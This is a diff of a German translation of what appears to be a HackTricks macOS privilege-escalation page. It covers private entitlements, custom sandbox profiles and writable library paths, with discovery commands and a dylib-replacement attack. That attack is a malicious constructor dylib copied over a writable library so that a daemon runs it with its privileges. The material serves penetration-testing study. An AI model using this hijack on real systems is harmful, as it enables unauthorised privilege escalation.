+| `com.apple.private.tcc.manager` | Vollständiger Lese-/Schreibzugriff auf die TCC-Datenbank |
+| `com.apple.private.tcc.allow` | Zugriff auf bestimmte TCC-Dienste |
+| `com.apple.private.security.no-sandbox` | Ausführung ohne Sandbox |
 | `com.apple.private.iokit` | Direkter Zugriff auf IOKit-Treiber |
 | `com.apple.private.kernel.\*` | Zugriff auf Kernel-Schnittstellen |
-| `com.apple.private.xpc.launchd.job-label` | launchd-Jobs registrieren/verwalten |
-| `com.apple.rootless.install` | In SIP-geschützte Pfade schreiben |
+| `com.apple.private.xpc.launchd.job-label` | launchd-Aufträge registrieren/verwalten |
+| `com.apple.rootless.install` | Schreibzugriff auf durch SIP geschützte Pfade |
 
-### Entdeckung
+### <span class="translation-source-anchor" id="discovery-3"></span>Entdeckung
+
 ```bash
 # Find third-party binaries with private entitlements
 find /Applications /usr/local -type f -perm +111 -exec sh -c '
-ents=$(codesign -d --entitlements - "{}" 2>&1)
-echo "$ents" | grep -q "com.apple.private" && {
-echo "=== {} ==="
-echo "$ents" | grep "com.apple.private" | head -10
-}
+  ents=$(codesign -d --entitlements - "{}" 2>&1)
+  echo "$ents" | grep -q "com.apple.private" && {
+    echo "=== {} ==="
+    echo "$ents" | grep "com.apple.private" | head -10
+  }
 ' \; 2>/dev/null
 
 # Using the scanner
@@ -305,15 +326,17 @@ SELECT path FROM executables
 WHERE privateEnts = 1 AND isAppleBin = 0
 ORDER BY privileged DESC;"
 ```
+
 ---
 
-## Benutzerdefinierte Sandbox-Profile (SBPL)
+## <span class="translation-source-anchor" id="custom-sandbox-profiles-sbpl"></span>Benutzerdefinierte Sandbox-Profile (SBPL)
 
-### Was sie sind
+### <span class="translation-source-anchor" id="what-they-are-1"></span>Was sie sind
 
-Binärdateien können **benutzerdefinierte Sandbox-Profile** enthalten, die in SBPL (Seatbelt Profile Language) geschrieben sind. Diese Profile können restriktiver ODER **permissiver** sein als die standardmäßige App Sandbox.
+Binärdateien können mit **benutzerdefinierten Sandbox-Profilen** ausgeliefert werden, die in SBPL (Seatbelt Profile Language) geschrieben sind. Diese Profile können restriktiver ODER **freizügiger** als die standardmäßige App Sandbox sein.
 
-### Prüfung benutzerdefinierter Profile
+### <span class="translation-source-anchor" id="auditing-custom-profiles"></span>Benutzerdefinierte Profile prüfen
+
 ```bash
 # Find custom sandbox profiles
 find /Applications /System -name "*.sb" -o -name "*.sbpl" 2>/dev/null
@@ -329,15 +352,17 @@ find /Applications /System -name "*.sb" -o -name "*.sbpl" 2>/dev/null
 # Example: Audit a sandbox profile for overly permissive rules
 cat /path/to/custom.sb | grep "(allow" | sort -u
 ```
+
 ---
 
-## Beschreibbare Bibliothekspfade
+## <span class="translation-source-anchor" id="writable-library-paths"></span>Beschreibbare Library-Pfade
 
-### Was sie sind
+### <span class="translation-source-anchor" id="what-they-are-2"></span>Was sie sind
 
-Wenn ein Binary eine dynamische Bibliothek aus einem Pfad lädt, in den der aktuelle Benutzer **schreiben** kann, kann die Bibliothek durch Schadcode ersetzt werden.
+Wenn ein Binärprogramm eine dynamische Bibliothek aus einem Pfad lädt, in den der aktuelle Benutzer **schreiben kann**, kann die Bibliothek durch schädlichen Code ersetzt werden.
 
-### Identifizierung
+### <span class="translation-source-anchor" id="discovery-4"></span>Entdeckung
+
 ```bash
 # Using the scanner — find privileged binaries loading from writable paths
 sqlite3 /tmp/executables.db "
@@ -351,10 +376,12 @@ LIMIT 30;"
 
 # Manual check: list library dependencies and check writability
 otool -L /path/to/binary | awk '{print $1}' | while read lib; do
-[ -f "$lib" ] && [ -w "$lib" ] && echo "WRITABLE: $lib"
+  [ -f "$lib" ] && [ -w "$lib" ] && echo "WRITABLE: $lib"
 done
 ```
-### Angriff: Dylib Replacement
+
+### <span class="translation-source-anchor" id="attack-dylib-replacement"></span>Angriff: Ersetzen einer Dylib
+
 ```bash
 # 1. Find the writable library
 otool -L /path/to/target-daemon | grep "/usr/local\|/opt\|Library"
@@ -367,24 +394,27 @@ cat > /tmp/evil.c << 'EOF'
 #include <stdio.h>
 __attribute__((constructor))
 void evil(void) {
-system("id > /tmp/escalated.txt");
+    system("id > /tmp/escalated.txt");
 }
 EOF
 cc -shared -o /tmp/evil.dylib /tmp/evil.c \
--Wl,-reexport_library,/tmp/original.dylib
+   -Wl,-reexport_library,/tmp/original.dylib
 
 # 4. Replace the library
 cp /tmp/evil.dylib /path/to/writable.dylib
 
 # 5. When the daemon restarts, it loads the evil dylib with daemon privileges
 ```
+
+
+
 ## <span class="translation-source-anchor" id="references"></span>Quellen
 
-- [1] [Apple Developer — Leitfaden zur Code-Signierung](https://developer.apple.com/library/archive/technotes/tn2206/_index.html)
-- [2] [Apple Developer — App Sandbox](https://developer.apple.com/library/archive/documentation/Security/Conceptual/AppSandboxDesignGuide/AboutAppSandbox/AboutAppSandbox.html)
-- [3] [Apple Developer — Entitlements](https://developer.apple.com/documentation/bundleresources/entitlements)
-- [4] [XNU — `bsd/sys/codesign.h` (Operationen `CS_OPS_*` und `CLEAR_LV_ENTITLEMENT`)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/sys/codesign.h)
+- [1] [Apple Developer – Leitfaden zur Codesignierung](https://developer.apple.com/library/archive/technotes/tn2206/_index.html)
+- [2] [Apple Developer – App Sandbox](https://developer.apple.com/library/archive/documentation/Security/Conceptual/AppSandboxDesignGuide/AboutAppSandbox/AboutAppSandbox.html)
+- [3] [Apple Developer – Berechtigungen](https://developer.apple.com/documentation/bundleresources/entitlements)
+- [4] [XNU — `bsd/sys/codesign.h` (`CS_OPS_*`-Operationen und `CLEAR_LV_ENTITLEMENT`)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/sys/codesign.h)
 - [5] [XNU — `bsd/kern/kern_proc.c` (Handler für `csops` / `CS_OPS_CLEAR_LV`)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/kern/kern_proc.c)
-- [6] [Eine neue Ära der macOS Sandbox Escapes: Einblicke in eine übersehene Angriffsfläche und die Entdeckung von mehr als 10 neuen Schwachstellen](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)
-- [7] [Analyse von CVE-2025-31191: Ein auf Security-scoped Bookmarks basierender macOS Sandbox Escape](https://www.microsoft.com/en-us/security/blog/2025/05/01/analyzing-cve-2025-31191-a-macos-security-scoped-bookmarks-based-sandbox-escape/)
+- [6] [Eine neue Ära von Sandbox-Ausbrüchen unter macOS: Einblick in eine übersehene Angriffsfläche und die Entdeckung von mehr als 10 neuen Schwachstellen](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)
+- [7] [Analyse von CVE-2025-31191: Ein Sandbox-Ausbruch unter macOS mithilfe sicherheitsbezogener Lesezeichen](https://www.microsoft.com/en-us/security/blog/2025/05/01/analyzing-cve-2025-31191-a-macos-security-scoped-bookmarks-based-sandbox-escape/)
 {{#include ../../../banners/hacktricks-training.md}}
